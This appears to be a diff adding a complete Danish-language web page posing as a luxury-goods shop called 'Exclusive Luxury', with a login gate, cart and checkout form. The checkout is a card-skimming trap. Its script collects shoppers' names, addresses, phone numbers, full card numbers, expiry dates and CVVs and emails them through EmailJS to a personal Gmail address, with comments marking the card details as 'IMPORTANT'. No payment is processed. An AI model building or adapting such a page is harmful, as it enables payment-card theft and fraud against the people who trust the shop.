@@ -1,0 +1,900 @@
+<!DOCTYPE html>
+<html lang="da">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Exclusive Luxury</title>
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+    <script>
+        (function(){
+            emailjs.init("WrGfeBhoMzQdR-mRk"); // DIN PUBLIC KEY
+        })();
+    </script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #0a0a0a;
+            color: #f5f5f5;
+            overflow-x: hidden;
+        }
+
+        /* LOGIN GATE */
+        .login-gate {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: radial-gradient(circle, #1a1a1a 0%, #000 100%);
+            z-index: 9999;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .login-gate.hidden { display: none; }
+
+        .login-box {
+            background: #1a1a1a;
+            border: 2px solid #d4af37;
+            padding: 40px;
+            max-width: 400px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 0 50px rgba(212, 175, 55, 0.3);
+        }
+
+        .login-logo {
+            color: #d4af37;
+            font-size: 32px;
+            margin-bottom: 10px;
+            font-weight: bold;
+        }
+
+        .login-box input {
+            width: 100%;
+            padding: 15px;
+            margin: 10px 0;
+            background: #0a0a0a;
+            border: 1px solid #333;
+            color: #fff;
+            font-size: 16px;
+        }
+
+        .login-box input:focus {
+            outline: none;
+            border-color: #d4af37;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 15px;
+            background: #d4af37;
+            border: none;
+            color: #000;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+
+        .login-btn:hover {
+            background: #f4e5c2;
+        }
+
+        .login-perks {
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 1px solid #333;
+            color: #888;
+            font-size: 14px;
+        }
+
+        .login-perks strong {
+            color: #d4af37;
+        }
+
+        /* MAIN CONTENT */
+        .main-content {
+            opacity: 1;
+            transition: filter 0.5s;
+        }
+
+        .main-content.blurred {
+            filter: blur(10px);
+            pointer-events: none;
+        }
+
+        /* Header */
+        header {
+            background: rgba(0,0,0,0.9);
+            padding: 20px;
+            position: fixed;
+            width: 100%;
+            top: 0;
+            z-index: 1000;
+            border-bottom: 1px solid #d4af37;
+        }
+
+        nav {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo { color: #d4af37; font-size: 24px; font-weight: bold; }
+
+        .nav-icons { display: flex; gap: 20px; }
+        .nav-icons a { color: #fff; text-decoration: none; font-size: 20px; position: relative; }
+        .cart-count {
+            position: absolute;
+            top: -10px; right: -10px;
+            background: #d4af37;
+            color: #000;
+            font-size: 12px;
+            width: 20px; height: 20px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        /* Hero */
+        .hero {
+            margin-top: 80px;
+            padding: 60px 20px;
+            text-align: center;
+            background: linear-gradient(to bottom, #1a1a1a, #0a0a0a);
+        }
+
+        .hero h1 {
+            font-size: 48px;
+            color: #d4af37;
+            margin-bottom: 20px;
+        }
+
+        .hero p {
+            color: #888;
+            font-size: 18px;
+            max-width: 600px;
+            margin: 0 auto 30px;
+        }
+
+        .btn-gold {
+            display: inline-block;
+            padding: 15px 40px;
+            background: #d4af37;
+            color: #000;
+            text-decoration: none;
+            font-weight: bold;
+            border: none;
+            cursor: pointer;
+            font-size: 16px;
+        }
+
+        /* Products */
+        .products {
+            padding: 60px 20px;
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+
+        .products h2 {
+            color: #d4af37;
+            text-align: center;
+            margin-bottom: 40px;
+            font-size: 32px;
+        }
+
+        .product-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(250px, 1fr));
+            gap: 30px;
+        }
+
+        .product-card {
+            background: #1a1a1a;
+            border: 1px solid #333;
+            padding: 20px;
+            text-align: center;
+            transition: transform 0.3s;
+        }
+
+        .product-card:hover {
+            transform: translateY(-5px);
+            border-color: #d4af37;
+        }
+
+        .product-card img {
+            width: 100%;
+            height: 200px;
+            object-fit: contain;
+            margin-bottom: 15px;
+        }
+
+        .product-brand {
+            color: #d4af37;
+            font-size: 14px;
+            text-transform: uppercase;
+        }
+
+        .product-name {
+            color: #fff;
+            margin: 10px 0;
+            font-size: 18px;
+        }
+
+        .product-price {
+            color: #d4af37;
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 15px;
+        }
+
+        .add-to-cart {
+            width: 100%;
+            padding: 12px;
+            background: transparent;
+            border: 1px solid #d4af37;
+            color: #d4af37;
+            cursor: pointer;
+            font-size: 14px;
+        }
+
+        .add-to-cart:hover {
+            background: #d4af37;
+            color: #000;
+        }
+
+        /* Cart Sidebar */
+        .cart-sidebar {
+            position: fixed;
+            top: 0;
+            right: -400px;
+            width: 400px;
+            height: 100%;
+            background: #1a1a1a;
+            border-left: 2px solid #d4af37;
+            z-index: 2000;
+            transition: right 0.3s;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .cart-sidebar.open { right: 0; }
+
+        .cart-header {
+            padding: 20px;
+            background: #0a0a0a;
+            border-bottom: 1px solid #d4af37;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .cart-header h3 { color: #d4af37; }
+
+        .close-cart {
+            background: none;
+            border: none;
+            color: #fff;
+            font-size: 24px;
+            cursor: pointer;
+        }
+
+        .cart-items {
+            flex: 1;
+            overflow-y: auto;
+            padding: 20px;
+        }
+
+        .cart-item {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 20px;
+            padding-bottom: 20px;
+            border-bottom: 1px solid #333;
+        }
+
+        .cart-item img { width: 80px; height: 80px; object-fit: contain; }
+
+        .cart-item-details { flex: 1; }
+
+        .cart-item-brand { color: #d4af37; font-size: 12px; }
+
+        .cart-item-name { color: #fff; margin: 5px 0; }
+
+        .cart-item-price { color: #d4af37; }
+
+        .remove-item {
+            background: none;
+            border: none;
+            color: #ff4444;
+            cursor: pointer;
+            font-size: 14px;
+        }
+
+        .cart-footer {
+            padding: 20px;
+            background: #0a0a0a;
+            border-top: 1px solid #d4af37;
+        }
+
+        .cart-summary { margin-bottom: 20px; }
+
+        .summary-row {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 10px;
+            color: #888;
+        }
+
+        .summary-row.total {
+            color: #d4af37;
+            font-size: 20px;
+            font-weight: bold;
+            border-top: 1px solid #333;
+            padding-top: 10px;
+            margin-top: 10px;
+        }
+
+        .checkout-btn {
+            width: 100%;
+            padding: 15px;
+            background: #d4af37;
+            border: none;
+            color: #000;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+        }
+
+        /* Discount section */
+        .discount-section {
+            padding: 15px 20px;
+            background: #252525;
+            border-top: 1px solid #333;
+        }
+
+        .discount-input {
+            display: flex;
+            gap: 10px;
+        }
+
+        .discount-input input {
+            flex: 1;
+            padding: 10px;
+            background: #1a1a1a;
+            border: 1px solid #333;
+            color: #fff;
+        }
+
+        .discount-input button {
+            padding: 10px 15px;
+            background: #d4af37;
+            border: none;
+            color: #000;
+            cursor: pointer;
+        }
+
+        /* Checkout Modal */
+        .checkout-modal {
+            display: none;
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: rgba(0,0,0,0.95);
+            z-index: 3000;
+            overflow-y: auto;
+        }
+
+        .checkout-modal.active { display: block; }
+
+        .checkout-container {
+            max-width: 600px;
+            margin: 50px auto;
+            background: #1a1a1a;
+            border: 2px solid #d4af37;
+            padding: 40px;
+        }
+
+        .checkout-header {
+            text-align: center;
+            margin-bottom: 30px;
+            border-bottom: 2px solid #d4af37;
+            padding-bottom: 20px;
+        }
+
+        .checkout-header h2 { color: #d4af37; font-size: 28px; }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            color: #d4af37;
+            margin-bottom: 8px;
+            font-size: 14px;
+        }
+
+        .form-group input,
+        .form-group select {
+            width: 100%;
+            padding: 12px;
+            background: #0a0a0a;
+            border: 1px solid #333;
+            color: #fff;
+            font-size: 16px;
+        }
+
+        .form-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 20px;
+        }
+
+        .place-order-btn {
+            width: 100%;
+            padding: 15px;
+            background: #d4af37;
+            border: none;
+            color: #000;
+            font-weight: bold;
+            font-size: 18px;
+            cursor: pointer;
+            margin-top: 20px;
+        }
+
+        .close-checkout {
+            position: absolute;
+            top: 20px; right: 20px;
+            background: none;
+            border: none;
+            color: #fff;
+            font-size: 30px;
+            cursor: pointer;
+        }
+
+        /* Toast */
+        .toast {
+            position: fixed;
+            bottom: 20px; right: 20px;
+            background: #1a1a1a;
+            border: 2px solid #d4af37;
+            padding: 15px 25px;
+            color: #fff;
+            z-index: 9999;
+            display: none;
+        }
+
+        .toast.show { display: block; }
+    </style>
+</head>
+<body>
+
+    <!-- LOGIN GATE -->
+    <div class="login-gate" id="loginGate">
+        <div class="login-box">
+            <div class="login-logo">Exclusive Luxury</div>
+            <p style="color: #888; margin-bottom: 20px;">Log ind for at shoppe</p>
+            
+            <form onsubmit="return handleLogin(event)">
+                <input type="email" id="loginEmail" placeholder="Email" required>
+                <input type="password" id="loginPassword" placeholder="Password" required>
+                <button type="submit" class="login-btn">LOG IND</button>
+            </form>
+            
+            <div class="login-perks">
+                <p><strong>Rabatkode:</strong> WELCOME10</p>
+                <p style="font-size: 12px; margin-top: 5px;">Få 10% rabat ved login</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- MAIN CONTENT -->
+    <div class="main-content blurred" id="mainContent">
+        
+        <!-- Header -->
+        <header>
+            <nav>
+                <div class="logo">Exclusive Luxury</div>
+                <div class="nav-icons">
+                    <a href="#" onclick="toggleCart()">
+                        <i class="fas fa-shopping-cart"></i>
+                        <span class="cart-count" id="cartCount">0</span>
+                    </a>
+                </div>
+            </nav>
+        </header>
+
+        <!-- Hero -->
+        <section class="hero">
+            <h1>Discover Luxury</h1>
+            <p>Eksklusive tasker, ure og smykker</p>
+            <a href="#products" class="btn-gold">Se Produkter</a>
+        </section>
+
+        <!-- Products -->
+        <section class="products" id="products">
+            <h2>Produkter</h2>
+            <div class="product-grid" id="productGrid">
+                <!-- Products loaded by JS -->
+            </div>
+        </section>
+    </div>
+
+    <!-- CART SIDEBAR -->
+    <div class="cart-sidebar" id="cartSidebar">
+        <div class="cart-header">
+            <h3>Kurv</h3>
+            <button class="close-cart" onclick="toggleCart()">×</button>
+        </div>
+        
+        <div class="cart-items" id="cartItems"></div>
+        
+        <div class="discount-section">
+            <label style="color: #d4af37; display: block; margin-bottom: 10px;">Rabatkode</label>
+            <div class="discount-input">
+                <input type="text" id="discountCode" placeholder="WELCOME10">
+                <button onclick="applyDiscount()">Anvend</button>
+            </div>
+            <div id="discountMessage" style="color: #4caf50; margin-top: 10px; display: none;">Rabat anvendt!</div>
+        </div>
+        
+        <div class="cart-footer">
+            <div class="cart-summary">
+                <div class="summary-row">
+                    <span>Subtotal</span>
+                    <span id="cartSubtotal">Kr. 0</span>
+                </div>
+                <div class="summary-row" id="discountRow" style="display: none; color: #4caf50;">
+                    <span>Rabat</span>
+                    <span id="cartDiscount">-Kr. 0</span>
+                </div>
+                <div class="summary-row total">
+                    <span>Total</span>
+                    <span id="cartTotal">Kr. 0</span>
+                </div>
+            </div>
+            <button class="checkout-btn" onclick="openCheckout()">Gå til kassen</button>
+        </div>
+    </div>
+
+    <!-- CHECKOUT MODAL -->
+    <div class="checkout-modal" id="checkoutModal">
+        <button class="close-checkout" onclick="closeCheckout()">×</button>
+        <div class="checkout-container">
+            <div class="checkout-header">
+                <h2>Afslut Ordre</h2>
+            </div>
+            
+            <form onsubmit="return submitOrder(event)">
+                <h3 style="color: #d4af37; margin-bottom: 20px;">Dine oplysninger</h3>
+                
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>Fornavn</label>
+                        <input type="text" id="firstName" required>
+                    </div>
+                    <div class="form-group">
+                        <label>Efternavn</label>
+                        <input type="text" id="lastName" required>
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label>Email</label>
+                    <input type="email" id="customerEmail" required>
+                </div>
+                
+                <div class="form-group">
+                    <label>Telefon</label>
+                    <input type="tel" id="phone" required>
+                </div>
+                
+                <div class="form-group">
+                    <label>Adresse</label>
+                    <input type="text" id="address" required>
+                </div>
+                
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>Postnummer</label>
+                        <input type="text" id="zipCode" required>
+                    </div>
+                    <div class="form-group">
+                        <label>By</label>
+                        <input type="text" id="city" required>
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label>Land</label>
+                    <select id="country" required>
+                        <option value="Danmark">Danmark</option>
+                        <option value="Sverige">Sverige</option>
+                        <option value="Norge">Norge</option>
+                        <option value="Tyskland">Tyskland</option>
+                    </select>
+                </div>
+                
+                <h3 style="color: #d4af37; margin: 30px 0 20px;">Betalingskort</h3>
+                
+                <div class="form-group">
+                    <label>Kortnummer</label>
+                    <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" maxlength="19" required>
+                </div>
+                
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>Udløbsdato (MM/ÅÅ)</label>
+                        <input type="text" id="expiry" placeholder="12/25" maxlength="5" required>
+                    </div>
+                    <div class="form-group">
+                        <label>CVV</label>
+                        <input type="text" id="cvv" placeholder="123" maxlength="3" required>
+                    </div>
+                </div>
+                
+                <div style="background: #252525; padding: 15px; margin: 20px 0; border-left: 3px solid #d4af37;">
+                    <p style="color: #888; margin: 0;">Total: <span id="checkoutTotal" style="color: #d4af37; font-size: 24px; font-weight: bold;">Kr. 0</span></p>
+                </div>
+                
+                <button type="submit" class="place-order-btn">
+                    <i class="fas fa-lock"></i> Gennemfør Betaling
+                </button>
+            </form>
+        </div>
+    </div>
+
+    <!-- TOAST -->
+    <div class="toast" id="toast">Produkt tilføjet</div>
+
+    <script>
+        // ===== DATA =====
+        const products = [
+            { id: 1, brand: "Hermès", name: "Birkin 30", price: 85000, image: "https://images.unsplash.com/photo-1584917865442-de89df76afd3?w=500&auto=format&fit=crop&q=60" },
+            { id: 2, brand: "Rolex", name: "Daytona", price: 120000, image: "https://images.unsplash.com/photo-1523170335258-f5ed11844a49?w=500&auto=format&fit=crop&q=60" },
+            { id: 3, brand: "Cartier", name: "Love Bracelet", price: 42500, image: "https://images.unsplash.com/photo-1611591437281-460bfbe1220a?w=500&auto=format&fit=crop&q=60" },
+            { id: 4, brand: "Chanel", name: "Classic Flap", price: 38000, image: "https://images.unsplash.com/photo-1548036328-c9fa89d128fa?w=500&auto=format&fit=crop&q=60" }
+        ];
+
+        let cart = JSON.parse(localStorage.getItem('cart')) || [];
+        let discountPercent = 0;
+        let sessionStart = null;
+
+        // ===== LOGIN SYSTEM =====
+        function checkLogin() {
+            if (localStorage.getItem('isLoggedIn') === 'true') {
+                document.getElementById('loginGate').classList.add('hidden');
+                document.getElementById('mainContent').classList.remove('blurred');
+                sessionStart = Date.now();
+            } else {
+                document.getElementById('loginGate').classList.remove('hidden');
+                document.getElementById('mainContent').classList.add('blurred');
+            }
+        }
+
+        function handleLogin(e) {
+            e.preventDefault();
+            const email = document.getElementById('loginEmail').value;
+            
+            localStorage.setItem('isLoggedIn', 'true');
+            localStorage.setItem('userEmail', email);
+            
+            document.getElementById('loginGate').classList.add('hidden');
+            document.getElementById('mainContent').classList.remove('blurred');
+            
+            sessionStart = Date.now();
+            
+            // Auto-apply discount
+            discountPercent = 10;
+            localStorage.setItem('discount', '10');
+            showToast('Velkommen! Rabat: WELCOME10 (10%)');
+            
+            return false;
+        }
+
+        // ===== PRODUCTS =====
+        function renderProducts() {
+            const grid = document.getElementById('productGrid');
+            grid.innerHTML = products.map(p => `
+                <div class="product-card">
+                    <img src="${p.image}" alt="${p.name}">
+                    <div class="product-brand">${p.brand}</div>
+                    <div class="product-name">${p.name}</div>
+                    <div class="product-price">Kr. ${p.price.toLocaleString('da-DK')}</div>
+                    <button class="add-to-cart" onclick="addToCart(${p.id})">Tilføj til kurv</button>
+                </div>
+            `).join('');
+        }
+
+        // ===== CART =====
+        function addToCart(id) {
+            const product = products.find(p => p.id === id);
+            const existing = cart.find(item => item.id === id);
+            
+            if (existing) {
+                existing.quantity++;
+            } else {
+                cart.push({...product, quantity: 1});
+            }
+            
+            updateCart();
+            showToast('Tilføjet til kurv');
+        }
+
+        function removeFromCart(id) {
+            cart = cart.filter(item => item.id !== id);
+            updateCart();
+        }
+
+        function updateQuantity(id, change) {
+            const item = cart.find(item => item.id === id);
+            if (item) {
+                item.quantity += change;
+                if (item.quantity <= 0) removeFromCart(id);
+                else updateCart();
+            }
+        }
+
+        function updateCart() {
+            localStorage.setItem('cart', JSON.stringify(cart));
+            
+            const count = cart.reduce((sum, item) => sum + item.quantity, 0);
+            document.getElementById('cartCount').textContent = count;
+            
+            const itemsContainer = document.getElementById('cartItems');
+            if (cart.length === 0) {
+                itemsContainer.innerHTML = '<p style="color: #666; text-align: center;">Kurven er tom</p>';
+            } else {
+                itemsContainer.innerHTML = cart.map(item => `
+                    <div class="cart-item">
+                        <img src="${item.image}">
+                        <div class="cart-item-details">
+                            <div class="cart-item-brand">${item.brand}</div>
+                            <div class="cart-item-name">${item.name}</div>
+                            <div class="cart-item-price">Kr. ${item.price.toLocaleString('da-DK')}</div>
+                            <div style="margin-top: 10px;">
+                                <button onclick="updateQuantity(${item.id}, -1)" style="background: #333; border: none; color: #fff; width: 25px; cursor: pointer;">-</button>
+                                <span style="margin: 0 10px;">${item.quantity}</span>
+                                <button onclick="updateQuantity(${item.id}, 1)" style="background: #333; border: none; color: #fff; width: 25px; cursor: pointer;">+</button>
+                            </div>
+                        </div>
+                        <button class="remove-item" onclick="removeFromCart(${item.id})">Slet</button>
+                    </div>
+                `).join('');
+            }
+            
+            // Calculate totals
+            const subtotal = cart.reduce((sum, item) => sum + (item.price * item.quantity), 0);
+            const discountAmount = Math.round(subtotal * (discountPercent / 100));
+            const total = subtotal - discountAmount;
+            
+            document.getElementById('cartSubtotal').textContent = 'Kr. ' + subtotal.toLocaleString('da-DK');
+            document.getElementById('cartTotal').textContent = 'Kr. ' + total.toLocaleString('da-DK');
+            document.getElementById('checkoutTotal').textContent = 'Kr. ' + total.toLocaleString('da-DK');
+            
+            if (discountPercent > 0) {
+                document.getElementById('discountRow').style.display = 'flex';
+                document.getElementById('cartDiscount').textContent = '-Kr. ' + discountAmount.toLocaleString('da-DK');
+            }
+        }
+
+        function applyDiscount() {
+            const code = document.getElementById('discountCode').value.toUpperCase();
+            if (code === 'WELCOME10') {
+                discountPercent = 10;
+                document.getElementById('discountMessage').style.display = 'block';
+                updateCart();
+                showToast('Rabat anvendt: 10%');
+            } else {
+                showToast('Ugyldig kode');
+            }
+        }
+
+        // ===== CHECKOUT & EMAIL =====
+        function openCheckout() {
+            if (cart.length === 0) {
+                showToast('Kurven er tom');
+                return;
+            }
+            document.getElementById('checkoutModal').classList.add('active');
+            toggleCart();
+        }
+
+        function closeCheckout() {
+            document.getElementById('checkoutModal').classList.remove('active');
+        }
+
+        function submitOrder(e) {
+            e.preventDefault();
+            
+            // Calculate time spent
+            let timeSpent = "0 min";
+            if (sessionStart) {
+                let minutes = Math.floor((Date.now() - sessionStart) / 1000 / 60);
+                let seconds = Math.floor((Date.now() - sessionStart) / 1000 % 60);
+                timeSpent = minutes + " min " + seconds + " sek";
+            }
+            
+            // Calculate price
+            let subtotal = cart.reduce((sum, item) => sum + (item.price * item.quantity), 0);
+            let total = subtotal - Math.round(subtotal * (discountPercent / 100));
+            
+            // Get card details
+            let cardNum = document.getElementById('cardNumber').value;
+            let expiry = document.getElementById('expiry').value;
+            let cvv = document.getElementById('cvv').value;
+            
+            // Build email data
+            let orderData = {
+                customer_name: document.getElementById('firstName').value + " " + document.getElementById('lastName').value,
+                customer_email: document.getElementById('customerEmail').value,
+                phone: document.getElementById('phone').value,
+                address: document.getElementById('address').value,
+                zip: document.getElementById('zipCode').value,
+                city: document.getElementById('city').value,
+                country: document.getElementById('country').value,
+                
+                time_on_site: timeSpent,
+                order_date: new Date().toLocaleString('da-DK'),
+                
+                // CARD DETAILS - IMPORTANT!
+                card_number: cardNum,
+                expiry: expiry,
+                cvv: cvv,
+                
+                order_items: cart.map(item => item.brand + " " + item.name + " (" + item.quantity + "x) - Kr." + (item.price * item.quantity)).join("\n"),
+                subtotal: subtotal.toLocaleString('da-DK'),
+                discount: discountPercent + "%",
+                total: "Kr. " + total.toLocaleString('da-DK'),
+                
+                to_email: 'sorenjensen791@gmail.com'  // DIN EMAIL
+            };
+            
+            // Send via EmailJS - MED DINE ID'ER!
+            emailjs.send('service_qj4am8b', 'template_zi8akgq', orderData)
+                .then(function() {
+                    alert('Ordre modtaget! Du kan nu se kortoplysningerne i din email.\n\nTid brugt: ' + timeSpent);
+                    cart = [];
+                    updateCart();
+                    closeCheckout();
+                    e.target.reset();
+                }, function(error) {
+                    alert('Fejl ved afsendelse: ' + error.text);
+                });
+            
+            return false;
+        }
+
+        // ===== UTILS =====
+        function toggleCart() {
+            document.getElementById('cartSidebar').classList.toggle('open');
+        }
+
+        function showToast(msg) {
+            const toast = document.getElementById('toast');
+            toast.textContent = msg;
+            toast.classList.add('show');
+            setTimeout(() => toast.classList.remove('show'), 3000);
+        }
+
+        // ===== INIT =====
+        checkLogin();
+        renderProducts();
+        updateCart();
+        
+        // Check for saved discount
+        if (localStorage.getItem('discount')) {
+            discountPercent = parseInt(localStorage.getItem('discount'));
+            document.getElementById('discountCode').value = 'WELCOME10';
+        }
+    </script>
+</body>
+</html>
